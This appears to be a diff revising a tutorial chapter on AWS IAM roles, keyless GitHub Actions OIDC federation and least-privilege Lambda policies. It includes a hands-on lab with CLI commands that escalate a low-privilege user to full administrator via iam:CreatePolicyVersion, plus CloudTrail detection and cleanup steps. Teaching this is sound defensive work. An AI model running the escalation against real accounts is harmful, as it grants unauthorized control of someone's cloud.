@@ -1,12 +1,12 @@
 ---
 title: 'AWS IAM: Who Can Do What in Your Cloud'
-series: Cloud App Security
+series: Authentication & Cloud Identity
 seriesSlug: cloud-app-security
 chapter: Software identity
 order: 9
 level: Advanced
-summary: 'Least privilege, keyless CI/CD and an IAM privilege escalation lab.'
-date: '2027-03-01'
+summary: 'Replace static cloud keys with IAM roles and keyless GitHub Actions OIDC, test IAM policy evaluation live, and walk through a privilege escalation lab.'
+date: '2026-12-27'
 tier: free
 tags:
   - aws
@@ -17,56 +17,91 @@ tags:
 draft: true
 ---
 
-## Background: how we got here
+In Session 8, mTLS proved *which* service was calling without shared secrets — yet it didn't define fine-grained cloud permissions, and running your own PKI is real overhead. Meanwhile, in early AWS accounts, teams created IAM users with long-lived `AKIA...` access keys and pasted them into CI/CD secrets and laptop `.env` files.
 
-**What came before:** services could identify each other, while cloud accounts started with a root login, then IAM users and long-lived access keys.
+<EvolutionBridge
+  previous="mTLS & long-lived static cloud access keys"
+  current="AWS IAM Roles & OIDC Federation"
+  next="OAuth for Services & Devices"
+  securityGap="Static AWS access keys leaked in Git repos, build logs, and compromised laptops stay valid forever until someone notices — and a single overly permissive IAM action like iam:CreatePolicyVersion lets a low-privilege identity escalate straight to full account Administrator."
+  devReality="Manually rotating static CI/CD secrets across dozens of repositories breaks deploys at the worst moments, and spinning up your own private CA just to call DynamoDB or S3 is unnecessary operational work inside AWS."
+  whatChanges="IAM Roles + STS issue short-lived, automatically rotated credentials scoped to exact cloud actions and resources, and GitHub Actions OIDC federation lets pipelines assume roles with zero stored AWS keys."
+  stillOpen="IAM governs AWS APIs — it doesn't help when a background job needs to call a third-party non-AWS API, or when a TV / CLI tool needs a human to approve login without a browser."
+/>
 
-**Why it wasn't enough:**
+<PlainEnglishExplainer
+  title="Explain it simply: Cognito vs. IAM Roles & STS"
+  analogy="Cognito is the front desk checking who your app's customers are. AWS IAM is the facility manager deciding which rooms your staff (Lambda functions, CI pipelines, engineers) are allowed to enter. Instead of giving every contractor a permanent metal master key (static access keys), STS hands them a temporary visitor pass that expires in 15 minutes and only opens one specific storage room."
+  takeaway="Never store static AWS access keys when an IAM Role + STS temporary credentials (or OIDC federation) can mint short-lived access on demand."
+/>
 
-- Keys leaked from code and CI settings and lived forever.
-- Certificates identify a caller but don't define permissions on cloud resources.
-
-**What this adds:** **roles and STS** issue short-lived credentials with explicit policies, and **OIDC federation** removes stored secrets from pipelines.
-
-**What it leaves open:** IAM governs your cloud. Your own APIs, outside partners and devices need a portable standard.
-
-```mermaid
-flowchart TD
-    N0["mTLS"] --> N1["AWS IAM"] --> N2["OAuth for services"]
-    style N1 stroke-width:4px
-```
-
-## The basics
+## Keyless GitHub Actions → AWS STS (diagram + walkthrough)
 
 ```mermaid
 flowchart LR
-    W[Workload or person] -->|assume role| S[STS]
-    T[Trust policy] --> S
-    S -->|temporary credentials| W
-    W -->|signed request| P{Policy evaluation}
-    P -->|Allow| R[AWS resource]
-    P -->|Deny| X[Refused]
+    G["GitHub Actions Runner"] -->|"1. Request OIDC JWT"| O["GitHub OIDC"]
+    G -->|"2. AssumeRoleWithWebIdentity"| S["AWS STS"]
+    T["Trust Policy (pinned aud + sub)"] --> S
+    S -->|"3. Short-lived credentials"| G
+    G -->|"4. Signed AWS API call"| P{"Allow - Deny ∩ Boundary ∩ SCP"}
+    P -->|"Permit"| R["AWS Resource (DynamoDB / S3)"]
+    P -->|"Deny"| X["AccessDenied"]
 ```
 
-Cognito answers *"who is your user?"* IAM answers *"what can this identity do in AWS?"*
+Click through the 4 steps below to see how a GitHub Actions job deploys to AWS without a single stored AWS secret:
 
-| Concept | Meaning |
-|---|---|
-| User | Long-term identity. Avoid access keys where possible |
-| Role | Identity assumed for temporary credentials |
-| Identity policy | What an identity may do |
-| Resource policy | Who may access a resource |
-| Trust policy | Who may assume a role |
-| SCP / permissions boundary | A ceiling; grants nothing by itself |
-| STS | Issues temporary credentials |
+<FlowExplorer
+  title="How GitHub Actions assumes an AWS role with zero stored keys"
+  steps={[
+    {
+      title: 'Job requests an OIDC JWT from GitHub',
+      from: 'GitHub Actions Runner',
+      to: 'GitHub OIDC Provider',
+      payload: 'JWT claims: { iss: "token.actions.githubusercontent.com", aud: "sts.amazonaws.com", sub: "repo:owner@id/repo@id:environment:prod" }',
+      detail: 'Because the workflow has permissions: id-token: write, GitHub signs a short-lived JWT proving the exact repository, owner, and environment running right now.',
+    },
+    {
+      title: 'Swap JWT for temporary AWS keys',
+      from: 'GitHub Actions Runner',
+      to: 'AWS STS (AssumeRoleWithWebIdentity)',
+      payload: 'POST sts.amazonaws.com  Action=AssumeRoleWithWebIdentity&RoleArn=.../gha-deploy&WebIdentityToken=<jwt>',
+      detail: 'The runner sends that signed GitHub JWT to AWS STS and asks to assume the gha-deploy role.',
+    },
+    {
+      title: 'AWS checks the Trust Policy',
+      from: 'AWS STS',
+      to: 'Role Trust Policy',
+      payload: 'Verify GitHub signature + aud === "sts.amazonaws.com" + exact sub matches prod environment',
+      detail: 'STS verifies the JWT against GitHub’s public keys and checks the role’s Trust Policy conditions. Only the exact repo + prod environment passes.',
+      attackNote: 'A wildcard trust condition like repo:myorg* or omitting the branch/environment lets any fork, PR, or unrelated repo assume your production deploy role!',
+    },
+    {
+      title: 'Temporary credentials evaluate against IAM policies',
+      from: 'AWS STS',
+      to: 'GitHub Actions → AWS API',
+      payload: 'Short-lived AccessKeyId + SecretAccessKey + SessionToken (expires automatically)',
+      detail: 'Every AWS API call is then checked against the role’s Identity Policy, any Permissions Boundary, and Organization SCPs — remember: explicit Deny always wins.',
+    },
+  ]}
+/>
 
-**Evaluation, simplified:** everything is denied by default, an explicit `Deny` always wins, and an applicable ceiling must permit what an `Allow` grants.
+## Interactive lab: test how AWS IAM evaluates Allow, Deny, Boundaries & SCPs
 
-## Developer: build it
+Before touching AWS, flip the four IAM layers below to build intuition for why **Permissions Boundaries and SCPs** act as hard safety ceilings (even if someone tries to grant themselves `*:*`).
 
-### 1. Least privilege for Lambda
+<SecuritySandbox mode="iam-policy" />
 
-Add a table to the template:
+## Hands-on: let's build least-privilege Lambda IAM + keyless CI/CD
+
+<LabStep
+  id="part9-ddb-table"
+  step={1}
+  title="Add a DynamoDB Notes table and least-privilege Lambda policy to template.yaml"
+  why="Instead of attaching AmazonDynamoDBFullAccess, we scope the Lambda's IAM role to the exact table ARN and only the actions it needs. Notice also that IAM protects AWS resources, NOT separation between individual app users — we will enforce per-user isolation in code in Session 11."
+  expect="sam deploy creates the Notes table and attaches a tight inline IAM policy scoped only to Notes.Arn."
+>
+
+Add the table under `Resources` in `template.yaml` (from Sessions 3–4):
 
 ```yaml
   Notes:
@@ -81,7 +116,7 @@ Add a table to the template:
       ProvisionedThroughput: { ReadCapacityUnits: 1, WriteCapacityUnits: 1 }
 ```
 
-Add to the `Api` function's `Properties`:
+And add this under your `Api` function's `Properties`:
 
 ```yaml
       Policies:
@@ -91,13 +126,17 @@ Add to the `Api` function's `Properties`:
               Resource: !GetAtt Notes.Arn
 ```
 
-The role is shared by all users, so **IAM does not separate one user's notes from another's here**. Your code must take `userId` from the verified `claims.sub`, never from the request.
+</LabStep>
 
-### 2. Keyless CI/CD with OIDC
+<LabStep
+  id="part9-oidc-role"
+  step={2}
+  title="Set up keyless GitHub Actions OIDC in AWS"
+  why="This replaces static AWS_ACCESS_KEY_ID / AWS_SECRET_ACCESS_KEY repo secrets with a strict Trust Policy pinned to both aud and the exact prod environment sub claim."
+  expect="Running the whoami GitHub Actions workflow prints your assumed gha-deploy role ARN via aws sts get-caller-identity — and fails if you remove environment: prod."
+>
 
-GitHub Actions can swap an OIDC token for temporary AWS credentials, so no access keys are stored.
-
-One-time provider setup:
+Register GitHub as an OIDC provider once per account:
 
 ```bash
 aws iam create-open-id-connect-provider \
@@ -105,7 +144,7 @@ aws iam create-open-id-connect-provider \
   --client-id-list sts.amazonaws.com
 ```
 
-Trust policy (`trust.json`):
+Create `trust.json` *(note: repos created, renamed, or transferred after July 15, 2026 include numeric `@<OWNER_ID>` and `@<REPO_ID>` in `sub`; older repos that haven't opted in use `repo:<OWNER>/<REPO>:environment:prod`)*:
 
 ```json
 {
@@ -126,17 +165,16 @@ Trust policy (`trust.json`):
 }
 ```
 
-> **Check your `sub` format.** Repositories created, renamed or transferred after July 15, 2026 include numeric owner and repository IDs, as above. Older repositories that haven't opted in use `repo:<OWNER>/<REPO>:environment:prod`.
+Create the role (it starts with zero permissions — attach only what your deploy needs):
 
 ```bash
 aws iam create-role --role-name gha-deploy \
   --assume-role-policy-document file://trust.json
 ```
 
-The new role has no permissions. Attach only what the deployment needs.
+Test it from `.github/workflows/whoami.yml` (and restrict which branches can deploy to `prod` in GitHub Settings):
 
 ```yaml
-# .github/workflows/whoami.yml
 name: whoami
 on: { workflow_dispatch: {} }
 permissions:
@@ -147,23 +185,30 @@ jobs:
     runs-on: ubuntu-latest
     environment: prod
     steps:
-      - uses: aws-actions/configure-aws-credentials@v6  # pin to a commit SHA
+      - uses: aws-actions/configure-aws-credentials@v6  # pin to a full commit SHA in prod
         with:
           role-to-assume: arn:aws:iam::<ACCOUNT>:role/gha-deploy
           aws-region: us-west-2
       - run: aws sts get-caller-identity
 ```
 
-Also restrict which branches can deploy to the `prod` environment in GitHub.
+</LabStep>
 
-## Security: break it
+## Hands-on: now let's break IAM (privilege escalation via `CreatePolicyVersion`)
 
-### Lab: privilege escalation through policy versions
+One of the most famous AWS IAM mistakes is granting a user or role permission to edit a policy attached to themselves. Even if their policy currently allows **nothing else**, `iam:CreatePolicyVersion` alone is equivalent to full Administrator!
 
-A user who can create a new version of a policy attached to themselves can grant themselves anything. Use a disposable account.
+<LabStep
+  id="part9-privesc-lab"
+  step={3}
+  title="Reproduce iam:CreatePolicyVersion escalation in a disposable lab account (and clean up right after)"
+  why="Seeing a user with ONLY iam:CreatePolicyVersion promote themselves to Action: * in two CLI commands makes IAM privilege-escalation graphs immediately concrete — and shows how to spot the event in CloudTrail."
+  expect="aws iam list-users --profile attacker succeeds right after setting v2 as default, and aws cloudtrail lookup-events surfaces the CreatePolicyVersion event."
+>
+
+Set up the vulnerable throwaway user as your lab admin:
 
 ```bash
-# Setup (as your lab admin)
 ACCOUNT=$(aws sts get-caller-identity --query Account --output text)
 ARN=arn:aws:iam::$ACCOUNT:policy/lab-weak
 cat > weak.json <<EOF
@@ -174,23 +219,28 @@ aws iam create-policy --policy-name lab-weak --policy-document file://weak.json
 aws iam create-user --user-name lab-attacker
 aws iam attach-user-policy --user-name lab-attacker --policy-arn $ARN
 aws iam create-access-key --user-name lab-attacker
-# Save these throwaway lab keys (delete them right after):
-aws configure --profile attacker
+aws configure --profile attacker   # save the throwaway keys
 ```
 
+Run the escalation as `lab-attacker`:
+
 ```bash
-# Attack
 cat > admin.json <<EOF
 {"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}
 EOF
 aws iam create-policy-version --profile attacker --policy-arn $ARN \
   --policy-document file://admin.json --set-as-default
 sleep 15
-aws iam list-users --profile attacker   # now works
+aws iam list-users --profile attacker   # now succeeds with full admin!
 ```
 
+Verify detection in CloudTrail, then **clean up immediately**:
+
 ```bash
-# Clean up immediately (as your lab admin)
+aws cloudtrail lookup-events --region us-east-1 \
+  --lookup-attributes AttributeKey=EventName,AttributeValue=CreatePolicyVersion
+
+# Tear down the throwaway lab user and policy right away
 aws iam list-access-keys --user-name lab-attacker
 aws iam delete-access-key --user-name lab-attacker --access-key-id <KEY_ID>
 aws iam detach-user-policy --user-name lab-attacker --policy-arn $ARN
@@ -200,58 +250,37 @@ aws iam delete-policy-version --policy-arn $ARN --version-id v1
 aws iam delete-policy --policy-arn $ARN
 ```
 
-**Fix:** don't let identities edit their own permissions. Use permissions boundaries and SCPs.
+*(Note: keep the `auth-lab` SAM stack until after Session 11, then clean it up with `sam delete --stack-name auth-lab`.)*
 
-### Other paths to check
+</LabStep>
 
-| Weakness | Risk |
-|---|---|
-| `iam:PassRole` on `*` plus compute creation | Run code as a more powerful role |
-| Trust `sub` like `repo:org*` | Unintended repositories can assume the role |
-| Trust allows any branch or pull request | Unreviewed code gets cloud access |
-| SSRF on EC2 with IMDSv1 | Instance credentials stolen |
-| Code injection in Lambda | Credentials read from environment variables |
-| Leaked access keys | Long-lived access until revoked |
+<SystemDesignCard
+  title="System design: AWS IAM roles, boundaries & OIDC federation"
+  statefulness="Short-lived STS tokens (15m–1h) + central AWS policy evaluation"
+  latency="Built into every AWS API call (SigV4 + STS cached)"
+  bestFit="Cloud workloads, Lambda/ECS/EKS, and keyless CI/CD pipelines"
+  useWhen={[
+    "Any AWS workload (Lambda, EC2, ECS, EKS via IRSA/Pod Identity) calls AWS services — always attach a dedicated per-service IAM role.",
+    "CI/CD pipelines (GitHub Actions, GitLab) deploy to AWS — use OIDC AssumeRoleWithWebIdentity with pinned aud and exact repo/environment sub.",
+    "Multiple teams share AWS accounts — apply Permissions Boundaries and Organization SCPs as hard non-bypassable ceilings.",
+  ]}
+  avoidWhen={[
+    "You are tempted to create an IAM User with long-lived AKIA access keys for an app or pipeline.",
+    "You expect an IAM role to separate end-user A's records from end-user B's inside a shared DynamoDB table (that is app-level authorization in Session 11).",
+    "A service needs to call an external third-party non-AWS REST API (use OAuth 2.0 Client Credentials in Session 10).",
+  ]}
+  scalingNote="Give every microservice its own minimal IAM role (never share one giant role across Lambdas) and alert on CloudTrail IAM mutations (CreatePolicyVersion, AttachRolePolicy, UpdateAssumeRolePolicy) so privilege escalation is caught in minutes."
+/>
 
-To test the GitHub trust policy, run the workflow without `environment: prod`. Role assumption should fail.
+<SpotTheBug
+  question="A developer attaches a Permissions Boundary to an IAM role that allows ONLY dynamodb:* and s3:*. Later, an attacker exploits iam:CreatePolicyVersion on that role's identity policy to add Action: '*', Resource: '*'. Can the attacker now call ec2:RunInstances?"
+  options={[
+    "Yes — the new identity policy explicitly says Allow Action: '*'.",
+    "No — a Permissions Boundary acts as a ceiling. Effective permissions are the intersection of the identity policy AND the boundary, so ec2:RunInstances is still denied.",
+    "Yes, unless CloudTrail is turned on.",
+  ]}
+  correctIndex={1}
+  explanation="That is the superpower of Permissions Boundaries and SCPs: even if an identity escalates its own policy to Action: '*', it can never step outside the ceiling defined by its boundary or Organization SCP."
+/>
 
-### Tools
-
-- **IAM Access Analyzer**: validate policies and find external access.
-- **Prowler**: posture audit, `prowler aws --services iam`.
-- **Pacu**: AWS exploitation framework; try `iam__privesc_scan`.
-- **CloudFox**: map attack paths, `cloudfox aws --profile lab all-checks`.
-- **Gitleaks / TruffleHog**: find committed keys.
-
-### Detect it
-
-```bash
-aws cloudtrail lookup-events --region us-east-1 \
-  --lookup-attributes AttributeKey=EventName,AttributeValue=CreatePolicyVersion
-```
-
-Alert on `CreatePolicyVersion`, `AttachUserPolicy`, `UpdateAssumeRolePolicy`, `CreateAccessKey`, and unexpected `AssumeRoleWithWebIdentity` calls.
-
-## Hardening checklist
-
-- [ ] MFA on root, no root access keys
-- [ ] Temporary credentials for people and pipelines
-- [ ] No wildcard actions or resources without a reason
-- [ ] `iam:PassRole` scoped to specific roles
-- [ ] OIDC trust pins `aud` and an exact `sub`
-- [ ] CloudTrail alerts on IAM changes
-- [ ] Unused roles and keys removed
-
-## Tear down the lab
-
-Part 11 reuses this stack, so run this after you finish it.
-
-```bash
-sam delete --stack-name auth-lab
-```
-
-Also delete the `gha-deploy` role and the OIDC provider if you don't need them, and check for leftover log groups and SAM deployment buckets.
-
----
-
-**Next:** [Part 10: OAuth for services and devices](/tutorials/cloud-app-security/10-oauth-services-devices)
+**Why we aren't done yet:** IAM governs AWS cloud APIs, and OIDC code flow covers people with browsers. What about a backend batch job calling a non-AWS API, or a smart TV / CLI tool with no browser at all? Let's tackle **OAuth for Services and Devices** next!
